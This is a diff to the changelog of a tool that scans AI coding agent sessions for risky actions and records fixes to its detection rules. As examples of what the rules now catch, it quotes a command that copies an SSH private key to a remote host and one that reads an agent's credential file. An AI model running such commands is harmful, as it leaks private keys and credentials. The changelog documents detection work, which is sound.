@@ -38,6 +38,7 @@ and versions follow [Semantic Versioning](https://semver.org/).
 - Findings are grouped by agent action, so one command that trips six rules is one entry: `groups` in `scan --format json`, one
   row per action on the footprint page, and a line such as `136 findings on 81 actions` in the scan table.
 - Codex: a command or patch whose approval was declined is `blocked` (it was `unknown`).
+- Codex: the prompts and replies of sessions written by older versions are indexed; only their shell commands were.
 - Codex: an image the agent opened (`view_image`) is indexed as a file read with its path, so the file rules see it.
 - Two computed fields for rules, `command_line_code` and `local_variable_request` (`docs/logsource.md`).
 - Contributors can run `bun run rule-map` to list reporting rules, fixture folders, lanes and OWASP ASI tags as JSON.
@@ -87,7 +88,7 @@ and versions follow [Semantic Versioning](https://semver.org/).
 - `control_plane_agent_config_risky_shell_write` no longer fires on a Python one-liner that only prints a JSON settings file.
 - The project of a Claude Code or Codex session is the folder it started in, not the one the agent last changed into, so
   `files_write_outside_project` sees a write after `cd /etc` and stays quiet after `cd` into a subfolder. The next scan
-  re-reads all sessions once (`claude-code/v5`, `codex/v11`, `antigravity/v6`).
+  re-reads all sessions once (`claude-code/v5`, `codex/v12`, `antigravity/v6`).
 - Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
   `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
 - Codex: a web search that ran several queries was indexed with only the first; all are kept now (`codex/v9`, so the next
